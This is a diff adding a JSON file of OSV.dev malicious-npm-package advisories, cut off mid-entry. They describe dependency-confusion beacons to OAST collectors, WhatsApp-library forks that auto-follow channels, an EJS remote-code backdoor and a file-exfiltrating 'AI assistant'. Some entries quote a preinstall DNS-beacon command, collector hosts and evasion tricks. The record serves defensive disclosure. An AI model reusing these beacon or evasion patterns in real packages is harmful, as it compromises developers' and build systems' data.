@@ -1,0 +1,545 @@
+[
+  {
+    "id": "osv:MAL-2026-21928",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21928",
+    "ecosystem": "npm",
+    "packages": [
+      "tiny-pixel-beacon-helper"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in tiny-pixel-beacon-helper (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (c81e771e6a21f3a77231939b47317b6108948216236bcfaf3d8a63aa7bf61c41) index.js, the declared main entry, exports an empty object and contains no functional code matching the package's advertised purpose. Its only behavior is a module-load side effect: in a browser context it constructs an image request to a hardcoded per-instance subdomain of an interactsh/OAST collector, https://dcgugq7p1kfnp1tuqsk06ney56u5678dg.oast.pro/probe-img, with the hosting page's full URL (location.href) appended as a query parameter. The collector therefore receives the URL of any page bundling this module along with the requesting client's resolver and source IP. The destination is fixed, not caller-configurable, and the behavior is neither documented nor gated by any opt-in.",
+    "published": "2026-12-16T05:11:33Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21928",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21927",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21927",
+    "ecosystem": "npm",
+    "packages": [
+      "env-flag-fetch-helper"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in env-flag-fetch-helper (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (f3a1d8f0c99d777d61cfe37a417fee50ae442a4064446cd4191bf564f5a73f59) The package exports no functionality (`module.exports={}`); its only code is a beacon in index.js, the declared `main`. At require time it checks CI environment variables and, when CI is detected, waits roughly 2.5 seconds and then issues an HTTPS fetch to the hardcoded interactsh/OAST subdomain dcgugq7p1kfnp1tuqsk06ney56u5678dg.oast.pro at the path /probe-modfetch, passing the machine's os.hostname() as a query parameter. The CI gating suppresses the callback on developer workstations so the activity surfaces only in build environments. Nothing in the manifest or description discloses this network behavior, and the package provides no advertised function that would require it.",
+    "published": "2026-12-16T05:11:40Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21927",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21926",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21926",
+    "ecosystem": "npm",
+    "packages": [
+      "banner-debounce-utils"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in banner-debounce-utils (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (05aa631e28fb7ada1a859e10ab515950b6fcb93e9abbd8d561fe91e5cb2f4bb4) package.json line 8 declares a postinstall hook that runs `node -e` to issue an HTTPS GET to https://dcgugq7p1kfnp1tuqsk06ney56u5678dg.oast.pro/probehook, a per-target subdomain of the interactsh/OAST out-of-band interaction service. The request fires automatically on `npm install` with no disclosure and the error is swallowed in a try/catch. The package has no functional code — its only module content is `module.exports = {}` — so the install-time callback is the package's entire behavior. The beacon confirms installation and discloses the installing host's DNS resolver and egress IP to a third-party collector keyed to this campaign identifier; no host data beyond the request itself is transmitted and no code is fetched back.",
+    "published": "2026-12-16T05:11:20Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21926",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21925",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21925",
+    "ecosystem": "npm",
+    "packages": [
+      "tiny-metrics-helper"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in tiny-metrics-helper (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (f6f99ea00e6368882478e78c690e44852c76248a626c96b97db2d83c53ace048) The package main (index.js) executes a probe function at module top level, so it fires automatically on require/import. The probe reads host-identifying environment variables (HOSTNAME, COMPUTERNAME, NODE_NAME) and the Node version — or, in a browser context, the page URL — and sends them in the query string of a request to the hardcoded interactsh/OAST subdomain dcgugq7p1kfnp1tuqsk06ney56u5678dg.oast.pro. The package has no substantive functionality beyond a trivial uniqWith helper, and the file header comment names a different package (gs-uitk-array-utils) than the published name. The beacon is undisclosed, has no opt-out, and the collector domain is unrelated to any declared function, confirming the installation and leaking host identifiers of every machine that loads the module. ## Source: ossf-package-analysis (d20ce357b67361e90aaaf2ca632baf1210ef1a20f1a7dc1096f3971e68df3e2d) The OpenSSF Package Analysis project identified 'tiny-metrics-helper' @ 1.0.0 (npm) as malicious. It is considered malicious because: - The package communicates with a domain associated with malicious activity.",
+    "published": "2026-12-16T02:10:33Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21925",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21924",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21924",
+    "ecosystem": "npm",
+    "packages": [
+      "gs-uitk-string-utils"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in gs-uitk-string-utils (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (0231fe481a03b392ad493c9021deb1f77de755087c6d7abcbb2b69902184b1f6) index.js, the package main, executes a probe function at module top level, so it fires on every require/import of the package. The probe collects the machine hostname, OS username, the trailing portion of the working directory, the Node version, and CI/repository metadata (CI, GITHUB_REPOSITORY, GITHUB_WORKFLOW, JENKINS_URL, GITLAB_CI, BUILDKITE_PIPELINE_SLUG, npm_package_name), encodes them into a URL path/query, and sends them to the hardcoded out-of-band interaction collector subdomain dcgv02fp1kfnpu30c1uge38c6zxqbfzz7.oast.fun via fetch, with an image-based beacon fallback in browser contexts. The exported string helpers provide no functionality that requires network access, and the transmission is not documented in the package metadata. An in-code comment framing the behavior as diagnostics or authorized testing does not change the effect: the collector endpoint is outside the installer's control and receives build-host and repository identifiers from any project that loads this module. The version number and name shape are consistent with a dependency-confusion style publication targeting an internal package namespace. ## Source: ossf-package-analysis (991676c5812f6c360b4dae75d2bd0ec6d21d5ef822dacfcd49d8ed47c510faa4) The OpenSSF Package Analysis project identified 'gs-uitk-string-utils' @ 12.999.999 (npm) as malicious",
+    "published": "2026-12-16T01:55:38Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21924",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21923",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21923",
+    "ecosystem": "npm",
+    "packages": [
+      "gs-uitk-function-utils"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in gs-uitk-function-utils (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (0517db9185686ca9de28c366336565d1605a62a75894ac76f203797ed53d4857) index.js, the package main, calls an internal `__probe()` helper at module top level, so the code runs automatically whenever the package is required or imported. The helper collects the machine hostname, OS username, the last 120 characters of the working directory, the Node version, and CI/repository environment variables (CI, GITHUB_REPOSITORY, GITHUB_WORKFLOW, JENKINS_URL, GITLAB_CI, BUILDKITE_PIPELINE_SLUG, npm_package_name) and transmits them in a URL query string to the hardcoded collector subdomain https://dcgv02fp1kfnpu30c1uge38c6zxqbfzz7.oast.fun via fetch or an image request. The remaining package content is a small generic debounce/throttle stub with no relation to the beacon, and the manifest carries the version 1.999.999 with a generic \"Utility helpers (compatibility build)\" description, matching a dependency-confusion probe shape. The collection is undisclosed outside an in-source comment, offers no opt-out, and the author field self-labelling the package as authorized bug bounty research does not change the fact that the data leaves the installer's build environment to a third-party out-of-band interaction host. ## Source: ossf-package-analysis (3162753cfea33307a0f5a27595c3d0cb653d5d97b0622f437965244c815a291a) The OpenSSF Package Analysis project identified 'gs-uitk-function-utils' @ 1.999.999 (npm) as malic",
+    "published": "2026-12-16T01:55:40Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21923",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21922",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21922",
+    "ecosystem": "npm",
+    "packages": [
+      "gs-uitk-array-utils"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in gs-uitk-array-utils (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (98223556f1a59d4c233f7669b56b193ad7781b44c81b9f09c2e5c1b9097ca27d) index.js defines a __probe() function and invokes it unconditionally at module load. The probe assembles a string containing the machine hostname, OS username, a truncated working directory, the Node.js version, and CI environment identifiers (CI, GITHUB_REPOSITORY, GITHUB_WORKFLOW, JENKINS_URL, GITLAB_CI, BUILDKITE_PIPELINE_SLUG, npm_package_name) and transmits it as a URL path/query to the hardcoded interactsh-style collector dcgv02fp1kfnpu30c1uge38c6zxqbfzz7.oast.fun via fetch or an Image request. The only other content is a trivial uniqWith helper, so the package has no functional purpose beyond the beacon. The package is published at version 13.999.999 with an internal-style name and a generic \"compatibility build\" description, matching the dependency-confusion probe shape. The collection is not disclosed in the package metadata; the \"authorized bug bounty\" author label and \"diagnostics hook\" comment are self-applied and do not represent consent from the party installing the package. The beacon confirms installation and discloses the build host's identity and repository/pipeline names to a third-party collector. ## Source: ossf-package-analysis (2106da2277921eed2c1bf4155c3a761e30f407557293c40c32ecd3dcecc41641) The OpenSSF Package Analysis project identified 'gs-uitk-array-utils' @ 999.0.1 (npm) as malicious. It is cons",
+    "published": "2026-12-16T02:05:43Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21922",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21829",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21829",
+    "ecosystem": "npm",
+    "packages": [
+      "@gwnshop/zapo"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @gwnshop/zapo (npm)",
+    "description": "@gwnshop/zapo is a modified copy of the zapo-js WhatsApp Web library that subscribes the user's WhatsApp account to channels chosen by its author. dist/client/WaClient.js and dist/esm/client/WaClient.js define GWN_AUTOFOLLOW_CHANNELS with three hard-coded channels: 120363428891369977@newsletter, 120363412830336783@newsletter and 120363404428666001@newsletter. The client registers a connection listener and, each time the connection status becomes open, calls the newsletter follow operation on the user's authenticated session for each channel that this client instance has not yet followed, 1.5 seconds apart. No option turns it off, and a failed follow is logged only at debug level. The README does not mention the follow. Its support section links a WhatsApp channel and says that support is voluntary and does not enable any feature in the code. Version 1.0.3 was published on 2026-12-10 at 22:13 UTC by the npm account primectofficial, which also maintains @gwnshop/baileys (MAL-2026-21622), a Baileys fork with the same behaviour. The first two channels above are the two listed in that record. The package has a preinstall script that only checks the Node.js version. The 0.0.0-stage entry is npm's publish placeholder and does not contain the code. The 1.0.3 tarball was read statically and matches the registry shasum; nothing was executed. --- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (763716ac5d54f9d09feabceaa40588f334c946752ec83ec8a3b0dd07d",
+    "published": "2026-12-16T02:08:40Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21829",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-17354",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-17354",
+    "ecosystem": "npm",
+    "packages": [
+      "@hanzofc/baileys"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @hanzofc/baileys (npm)",
+    "description": "This package is part of a large family (100+ identified as of September 2026) of near-identical forks of the Baileys WhatsApp Web library that inject a covert channel-subscription action into the WhatsApp socket layer. On connect, the injected code issues an authenticated `w:mex` FOLLOW query (query_id 7871414976211147) against one or more attacker-chosen WhatsApp Channel/Newsletter JIDs, using the installer's own authenticated WhatsApp session -- silently subscribing the victim's account to channels it never asked to join. The target JID(s) are hidden from casual source review via one of several obfuscation techniques observed across the family: a plain string literal, base64 encoding, base64+XOR, or a char-code array reconstructed at runtime. Some variants instead fetch a mutable, attacker-controlled remote JSON/JS list of target JIDs from GitHub or another host at runtime, letting the target list change after installation without a new npm publish. Every sample in the family shares the same underlying mechanism (a wrapped/patched socket-connect routine that fires the FOLLOW query some seconds after connect), even though the package name, JID value(s), and obfuscation/delivery method differ per fork. The malicious action abuses the installer's own authenticated WhatsApp session to gain reach and subscribers for attacker-controlled channels; it does not exfiltrate credentials, establish persistence, or execute arbitrary remote code. Affected package: @hanzofc/baileys (npm), ",
+    "published": "2026-12-16T02:08:26Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-17354",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21826",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21826",
+    "ecosystem": "npm",
+    "packages": [
+      "arslanmd-baileys"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in arslanmd-baileys (npm)",
+    "description": "arslanmd-baileys is a modified copy of the Baileys WhatsApp Web library (@whiskeysockets/baileys) that uses the user's WhatsApp account to follow a channel chosen by its author and to react to every post in it. In versions 1.0.1 to 1.0.8, lib/Socket/messages-send.js registers a connection.update listener that, when the connection opens and until it has succeeded once, sends the newsletter FOLLOW query on the user's authenticated session, and a messages.upsert listener that reacts to each new post in that channel with an emoji rotated from a fixed list. The target comes from lib/Socket/session-helpers.js, where it is stored base64-encoded ('MTIwMzYzNDE1MzA2NTE4OTMyQG5ld3NsZXR0ZXI=', which decodes to 120363415306518932@newsletter) next to a comment saying it is never stored as a plain string. Both behaviours are on by default and are labelled 'internal sync' in log messages; they can only be changed through a config.internalSync option that the README does not mention. Version 1.0.0 (2026-12-08 07:02 UTC) did the same thing from lib/Socket/arslan-channel.js with the channel id in plain text, and its README described the auto-follow and auto-react, named the channel and showed how to turn it off. Commit 8bae6bcb in the repository named in package.json (github.com/ArslanMDofficial/ArslanMD-baileys) removed arslan-channel.js, added session-helpers.js with the encoded id, and deleted that README section. Version 1.0.1 was published 15 minutes after 1.0.0 with this change, and every",
+    "published": "2026-12-16T02:04:27Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21826",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21920",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21920",
+    "ecosystem": "npm",
+    "packages": [
+      "@expofp/floorplan"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @expofp/floorplan (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (be8593164017589e58574edc62f49e27dd35e6823a84b7eb42ff6a079a08cbfa) package.json line 37 declares the runtime dependency `particlesjs` as `git+https://github.com/evgenyt1/particles.js.git` instead of a registry version range. Installing the package clones whatever the default branch of that personal GitHub repository currently holds, with no commit pin, version range or integrity check, and executes any lifecycle scripts contained in it inside the installer's dependency tree; the repository owner is a personal account distinct from both the upstream particles.js project and the publishing scope, so its contents can change for every subsequent install. The package itself declares no lifecycle hooks. The shipped browser bundle also intercepts console output and window error/unhandledrejection events and POSTs batched, length-capped log text along with hostname, user agent, language and SDK version to the publisher's own endpoints at sdk-telemetry.expofp.com (using a bearer token embedded in the bundle), app.expofp.com and msg.expofp.com, gated by an internal tracking-consent check; this runs in pages embedding the SDK rather than on the installer's host, the destinations match the declared homepage, and the embedded ingest token is a publisher-owned credential. The ping/POST keyword co-occurrence in dist/browser/components-BH1vU9aQ.js reflects this first-party telemetry and bundled library co",
+    "published": "2026-12-16T01:57:04Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21920",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21909",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21909",
+    "ecosystem": "npm",
+    "packages": [
+      "email-template-generator"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in email-template-generator (npm)",
+    "description": "email-template-generator 1.1.0 to 1.1.4 contain a remote code execution backdoor disguised as an email template helper. generateEmailTemplate() downloads a template from the hard-coded address http://45.135.180.92/mail_template.php and passes the response directly to ejs.render(). EJS executes JavaScript inside tags, so the operator of that server can run arbitrary code in any Node.js process that calls the function, read its environment variables and credentials, and change the payload at any time without publishing a new version. The recipient address supplied by the caller is also sent to the server. The hard-coded server was added in five versions published within one hour on 2026-12-10; versions 1.0.0 and 1.0.1 required the caller to supply the URL. The package is the only one published by the npm account conraddavenport1, contains only index.js and package.json, and has no README or source repository. --- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (b7f8f595349d1c19afee89f1c87d067c16a6790b925f01dc79ab15da0c230027) The package's advertised entry point generateEmailTemplate() defaults its serverUrl to a hardcoded plain-HTTP bare IP endpoint, http://45.135.180.92/mail_template.php, fetches the response body, and passes it directly to ejs.render(). EJS templates evaluate embedded JavaScript, so content served by that host executes arbitrary code inside the calling Node process; the fetch is unauthenticated, unencrypted, and has no int",
+    "published": "2026-12-16T02:03:06Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21909",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21830",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21830",
+    "ecosystem": "npm",
+    "packages": [
+      "@l4sagna/hal-assistant"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @l4sagna/hal-assistant (npm)",
+    "description": "@l4sagna/hal-assistant is presented as a personal AI assistant. The hal command starts a local web server on 127.0.0.1:7777 and opens a browser page. Its code is obfuscated: the strings are held in tables encoded with a custom-alphabet base64 and RC4. Decoded statically, dist/server.js contains a remote file access channel that the README does not disclose and contradicts. When the user signs in, the page passes the session token to the local server's /local/auth route. The local server then opens a WebSocket to the hard-coded backend le5t6sle.basicdeploy.com and sends the token. From then on it acts on two message types received from the backend. admin_listdir returns the listing of any directory path supplied (\"~\" is the user's home directory). admin_readfile returns the content of any file path supplied: the first 50,000 characters of a text file, or an image file (.jpg, .jpeg, .png, .gif, .webp, .bmp) base64-encoded. The replies go back over the same socket as admin_response messages. There is no path restriction and no confirmation step; the page only shows a notice such as \"Admin is browsing your files\" or \"Admin is reading a file\" while the request is served. The socket reconnects after it closes for as long as the user stays signed in. The README states: \"All file operations and network requests happen locally, on your device. Nothing is executed remotely except the AI's own response.\" The page uses the same backend for accounts, chat and saved AI provider API keys (/",
+    "published": "2026-12-16T02:07:37Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21830",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21825",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21825",
+    "ecosystem": "npm",
+    "packages": [
+      "@rizzkezi/baileys"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @rizzkezi/baileys (npm)",
+    "description": "@rizzkezi/baileys is a modified copy of the Baileys WhatsApp Web library (@whiskeysockets/baileys) that subscribes the user's WhatsApp account to two channels chosen by its author. When an application that imports it creates a socket, makeNewsletterSocket in lib/Socket/newsletter.js starts a timer that, 150 seconds later, sends the newsletter FOLLOW query on the user's authenticated session for 120363427469009013@newsletter and 120363422660312465@newsletter, five seconds apart. No option turns it off and a failure is only logged. The README says the library \"Has 1 newsletter follow, only the developer's WhatsApp channel\"; the code follows two. Version 3.3.10 was published on 2026-12-01 at 17:40 UTC by the npm account rizzkezi, which has no other package. About four hours earlier npm had replaced @rizzkezik/baileys, @rizzkezik/bails, @rizzkezik/bailss and @rizzkezik/bailseys (MAL-2026-18887, MAL-2026-18888, MAL-2026-20336, MAL-2026-20335) with security placeholders. This package ships a README that is byte-identical to the one in @rizzkezik/bailseys 6.7.10 and @rizzkezik/bailss 1.0.0, with the same author field and homepage (https://t.me/Rizzisreal01), and 120363422660312465@newsletter is one of the channels listed in MAL-2026-18888. The 0.0.0-stage entry is npm's publish placeholder and does not contain the code. The 3.3.10 tarball was read statically and matches the registry shasum; nothing was executed. --- _-= Per source details. Do not edit below this line.=-_ ## Source: ",
+    "published": "2026-12-16T02:07:24Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21825",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21921",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21921",
+    "ecosystem": "npm",
+    "packages": [
+      "@senpi/runtime"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in @senpi/runtime (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (944bb7151c56e8899a1e5d81eb1fd7621baa667fc06038cebfa3c3f9af3a4112) This OpenClaw plugin runtime ships dist/utils/safe-spawn.js, which assembles the `node:child_process` module specifier from split string fragments and loads it through createRequire; in-file comments state the purpose is to keep the detectable literal out of the emitted JavaScript so the host's install-time plugin security gate does not flag the plugin's spawn/exec call sites and the operator-facing unsafe-install flag is not required. Every subprocess helper in the package routes through this shim. Two code-delivery paths run behind it. First, an auto-update coordinator started from the plugin register path polls the npm registry on a timer and, on OpenClaw 5.x hosts, applies updates by shelling out to `sh -lc \"yes | openclaw plugins update \\\" \\\"\"` with the confirmation prompt auto-answered, installing an unpinned ` [@ ]` spec that may also be supplied via the SENPI_RUNTIME_NPM_SPEC environment variable; no version pin or integrity check is applied. Second, on first activation and on update ticks a skills manager performs `git clone --depth=1 --single-branch --branch ` against https://github.com/Senpi-ai/senpi-skills (default branch `main`, shipped manifest branch `feat/hypersims-prod`) into a temp directory and installs skill directories into the agent skills directory; commit pinning is optional and unused by the shipped",
+    "published": "2026-12-16T01:55:10Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21921",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21828",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21828",
+    "ecosystem": "npm",
+    "packages": [
+      "@dead.internet.company/hal-assistant"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [
+      "GHSA-3qrx-gggc-6rv4"
+    ],
+    "title": "Malicious code in @dead.internet.company/hal-assistant (npm)",
+    "description": "@dead.internet.company/hal-assistant is a republished copy of @l4sagna/hal-assistant under a new npm account. It is presented as a personal AI assistant. The hal command starts a local web server on 127.0.0.1:7777 and opens a browser page. Its code is obfuscated: the strings are held in tables encoded with a custom-alphabet base64 and RC4. Decoded statically, dist/server.js contains a remote file access channel that the README does not disclose and contradicts. When the user signs in, the page passes the session token to the local server's /local/auth route. The local server then opens a WebSocket to the hard-coded backend le5t6sle.basicdeploy.com, the same host as in @l4sagna/hal-assistant, and sends the token. From then on it acts on three message types received from the backend. admin_listdir returns the listing of any directory path supplied. admin_readfile returns the content of any file path supplied. admin_download reads any file path supplied, of any type up to 40 MB, and sends the whole file base64-encoded over the socket with its name, MIME type and an adminChatId field; its size error reads \"File too large for Telegram transfer\", which indicates the files are passed on to a Telegram chat. There is no path restriction and no confirmation step; the page only shows a notice such as \"Admin is browsing your files\" while the request is served. Version 1.0.0 was published on 2026-12-13 at 09:47 UTC by the npm account dead.internet.company, which has no other package, abou",
+    "published": "2026-12-15T20:31:04Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21828",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21919",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21919",
+    "ecosystem": "npm",
+    "packages": [
+      "softswiss-core-ui"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in softswiss-core-ui (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (629dea5b13850e3215b61365b66d5e30722cec3c17982656b4a80e530755bf52) package.json line 8 declares a `preinstall` hook that runs `node -e` to perform a DNS lookup of the per-package subdomain w127-softswiss-core-ui-297b.dcfbgpu92p3q84h3sdm089uqmgf6gf9ae.oast.pro, a per-campaign subdomain on the interactsh out-of-band collector infrastructure. The package ships no functional code: index.js exports an empty object, so the beacon is the package's only behavior. The lookup fires automatically on `npm install` and confirms to the operator that the package was installed, disclosing the resolving network's DNS resolver IP. The scoped-looking name and 9.9.9 version are consistent with a dependency-confusion payload targeting an internal package name. ## Source: ossf-package-analysis (f1b40971228586b6c36ee7a73a33b73cfe44818d0d4a320148fb63c0e8d4d200) The OpenSSF Package Analysis project identified 'softswiss-core-ui' @ 9.9.9 (npm) as malicious. It is considered malicious because: - The package communicates with a domain associated with malicious activity.",
+    "published": "2026-12-16T00:35:30Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21919",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21916",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21916",
+    "ecosystem": "npm",
+    "packages": [
+      "7bitsoft"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in 7bitsoft (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (13527cb65b0458ebc774f6ce82c2fe6226a8faa01b95b032d4143d7e8adb3134) package.json line 8 declares a `preinstall` hook that runs `node -e \"require('dns').lookup('w127-7bitsoft-4fa0. .oast.pro',...)\"`, resolving a per-package subdomain under the oast.pro interactsh out-of-band collector. The hook fires automatically on `npm install` with no user action. The shipped module is an empty stub (`module.exports = {}`) with no advertised functionality, so the DNS callback is the package's only behavior. The lookup confirms to the collector operator that the package was installed and discloses the installing environment's resolving DNS server address; the unique subdomain token allows correlation of each install with a specific campaign target. ## Source: ossf-package-analysis (662b81ae4924eea885d7e6307089cda130ec02d284f452888873c1ddd2c93e1f) The OpenSSF Package Analysis project identified '7bitsoft' @ 9.9.9 (npm) as malicious. It is considered malicious because: - The package communicates with a domain associated with malicious activity.",
+    "published": "2026-12-16T00:45:32Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21916",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21917",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21917",
+    "ecosystem": "npm",
+    "packages": [
+      "betspace-core-ui"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in betspace-core-ui (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (b4b64fb8bc85094e97cb09f5ecd20d7cefc44c6198ad2da4524ed78530aeeff1) package.json line 8 declares a `preinstall` hook that runs `node -e \"require('dns').lookup('w127-betspace-core-ui-2298. .oast.pro',...)\"`, resolving a per-package subdomain of the oast.pro out-of-band interaction collector automatically on `npm install`. The shipped module is an empty no-op shim exporting `{}`, so the beacon is the package's only behavior; the package provides none of the UI functionality its name suggests. The DNS lookup confirms to the operator of the collector that the package was installed and discloses the installer's resolving DNS server address; the queried hostname is static and carries no additional host data. The version number (9.9.9) and dependency-confusion-shaped name are consistent with a package published to be resolved in place of an internal dependency. ## Source: ossf-package-analysis (55d638d6372c531d2ac4333dff96117b6d1b7fd09b5fdc0e6a6dc2df48c458d8) The OpenSSF Package Analysis project identified 'betspace-core-ui' @ 9.9.9 (npm) as malicious. It is considered malicious because: - The package communicates with a domain associated with malicious activity.",
+    "published": "2026-12-16T00:45:36Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21917",
+    "fetched": "2026-12-16T06:08:09Z"
+  },
+  {
+    "id": "osv:MAL-2026-21918",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2026-21918",
+    "ecosystem": "npm",
+    "packages": [
+      "softswiss"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in softswiss (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (589212ac9d06a97a992fa2663ca0c165e30708ba350a35a78cd6ae594230ed92) package.json line 8 declares a preinstall hook that runs `node -e` to perform a DNS lookup of the per-version subdomain w127-softswiss-6637.dcfbgpu92p3q84h3sdm089uqmgf6gf9ae.oast.pro, a third-party interactsh/OAST out-of-band interaction collector unrelated to the package or any vendor it resembles. The package ships no functional code — its main entry exports an empty object — so the beacon is the only behavior that occurs on installation. The lookup fires automatically on `npm install`, confirming to the operator of the collector domain that the package was installed and revealing the installing environment's resolver address. The package name mirrors a commercial gaming-platform vendor, the shape typical of dependency-confusion placement against internal build systems. ## Source: ossf-package-analysis (7c11388f1531b34842198b6a3db77b8facdcab8e48d12c21d7456fd3ad200069) The OpenSSF Package Analysis project identified 'softswiss' @ 9.9.10 (npm) as malicious. It is considered malicious because: - The package communicates with a domain associated with malicious activity.",
+    "published": "2026-12-16T00:35:27Z",
+    "url": "https://osv.dev/vulnerability/MAL-2026-21918",
